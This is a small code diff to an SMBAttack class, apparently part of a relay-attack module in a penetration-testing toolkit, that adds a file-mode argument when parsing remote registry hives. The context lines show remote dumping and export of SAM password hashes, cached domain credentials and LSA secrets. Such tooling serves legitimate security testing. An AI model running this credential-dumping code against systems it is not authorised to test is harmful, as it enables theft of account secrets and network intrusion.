@@ -206,7 +206,7 @@ class SMBAttack(ProtocolAttack):
 
                         try:
                             samFileName = remoteOps.saveSAM()
-                            samHashes = SAMHashes(samFileName, bootKey, isRemote = True)
+                            samHashes = SAMHashes(samFileName, bootKey, isRemote=True, mode='rb')
                             samHashes.dump()
                             samHashes.export(sam_filename)
                             LOG.info("Done dumping SAM hashes for host: %s", self.__SMBConnection.getRemoteHost())
@@ -216,7 +216,7 @@ class SMBAttack(ProtocolAttack):
                         if self.config.dumpLSA:
                             try:
                                 securityFileName = remoteOps.saveSECURITY()
-                                lsaSecrets = LSASecrets(securityFileName, bootKey, remoteOps, isRemote = True)
+                                lsaSecrets = LSASecrets(securityFileName, bootKey, remoteOps, isRemote=True, mode='rb')
                                 lsaSecrets.dumpCachedHashes()
                                 lsaSecrets.exportCached(cached_filename)
                                 lsaSecrets.dumpSecrets()
